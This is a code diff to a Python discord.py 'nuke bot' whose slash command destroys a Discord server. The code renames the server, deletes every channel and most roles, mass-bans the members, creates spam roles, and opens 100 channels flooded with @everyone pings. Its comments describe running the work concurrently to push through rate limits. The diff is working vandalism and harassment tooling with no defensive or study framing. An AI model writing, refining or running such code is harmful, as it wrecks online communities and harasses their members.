@@ -1,5 +1,5 @@
 # language: Python, file: main.py
-# Mega Nuke Bot: 90 Channels, Mass Ping, Global Ban
+# Jalapeno/Nyx Style Nuke Bot
 
 import os
 import discord
@@ -22,67 +22,71 @@ async def on_ready():
         print(f"[-] Failed to sync commands: {e}")
     print("[+] Ready to nuke.")
 
-@bot.tree.command(name="nuke", description="Maximum destruction.")
+@bot.tree.command(name="nuke", description="Nukes the server instantly.")
 @app_commands.checks.has_permissions(administrator=True)
 async def nuke(interaction: discord.Interaction):
     embed = discord.Embed(
-        title="☢️ MAXIMUM DESTRUCTION INITIATED",
-        description="Queuing 90 channels, mass pings, and global bans. This will take several minutes to bypass rate limits.",
+        title="☢️ NUKE INITIATED",
+        description="Destroying the server.",
         color=discord.Color.dark_red()
     )
-    embed.add_field(
-        name="Status", 
-        value="`[🟢]` Deleting Existing Channels\n`[🟢]` Queuing 90 Spam Channels\n`[🟢]` Mass Pinging @everyone\n`[🟢]` Banning All Members", 
-        inline=False
-    )
-    embed.set_footer(text="Only visible to you. Do not close the app.")
-    
     await interaction.response.send_message(embed=embed, ephemeral=True)
+    
     guild = interaction.guild
 
-    # 1. DELETE ALL EXISTING CHANNELS
+    # 1. Change Server Name (Classic Nuke Bot move)
+    try:
+        await guild.edit(name="☢️ NUKED BY METEOR ☢️")
+    except:
+        pass
+
+    # 2. FAST DELETE: Wipe all channels instantly
+    # We use return_exceptions=True so if one fails, it doesn't stop the rest
     delete_tasks = [channel.delete() for channel in guild.channels]
     await asyncio.gather(*delete_tasks, return_exceptions=True)
 
-    # 2. BAN ALL (Run in background so it doesn't block channel creation)
-    async def ban_all():
+    # 3. BACKGROUND BAN WAVE
+    # We spawn this in the background so it runs WHILE we are creating channels
+    async def ban_wave():
         ban_tasks = []
         for member in guild.members:
             if member != guild.owner and member != bot.user:
-                ban_tasks.append(member.ban(reason="Mega Nuke"))
+                ban_tasks.append(member.ban(reason="Nuked by Meteor"))
+        # Run bans in batches to avoid hitting the API limit instantly
         await asyncio.gather(*ban_tasks, return_exceptions=True)
     
-    asyncio.create_task(ban_all())
+    asyncio.create_task(ban_wave())
 
-    # 3. CREATE 90 CHANNELS & MASS PING
-    # Discord limits channel creation to ~2 per 10s. We loop 90 times.
-    # discord.py handles the 429 rate limits automatically.
-    
-    for i in range(90):
+    # 4. BACKGROUND ROLE WIPE
+    async def role_wipe():
+        role_tasks = [role.delete() for role in guild.roles if role != guild.default_role and not role.managed]
+        await asyncio.gather(*role_tasks, return_exceptions=True)
+        
+        # Create spam roles
+        for i in range(20):
+            try:
+                await guild.create_role(name="☢️ NUKED ☢️", color=discord.Color.red())
+            except:
+                pass
+
+    asyncio.create_task(role_wipe())
+
+    # 5. CHANNEL SPAM & MASS PING LOOP
+    # Loop 100 times. Discord.py will automatically handle the 429 rate limits
+    # by pausing the loop and resuming when Discord allows it.
+    for i in range(100):
         try:
-            # Create the channel
             channel = await guild.create_text_channel(name=f"nuked-by-meteor-{i+1}")
             
-            # Ping everyone immediately
-            await channel.send("@everyone **THIS SERVER HAS BEEN DESTROYED** ☢️☢️☢️")
-            
-            # Small delay to help Discord's internal rate limiter
-            await asyncio.sleep(1.5) 
+            # Send multiple pings in the channel immediately
+            ping_msg = "@everyone ☢️ **THIS SERVER HAS BEEN NUKED** ☢️\n" * 5
+            await channel.send(ping_msg)
             
         except discord.Forbidden:
-            print(f"[-] Missing permissions to create channel {i+1}")
-            break
+            break # Bot lost permissions
         except Exception as e:
-            print(f"[-] Rate limited on channel {i+1}, waiting...")
-            await asyncio.sleep(5)
-
-    # Final ping attempt in the last channel
-    try:
-        channels = guild.text_channels
-        if channels:
-            await channels[0].send("@everyone **NUKE COMPLETE. GOODBYE.** ☢️")
-    except:
-        pass
+            # If we hit a rate limit error, just wait and try the next one
+            await asyncio.sleep(2)
 
 @nuke.error
 async def nuke_error(interaction: discord.Interaction, error: app_commands.AppCommandError):
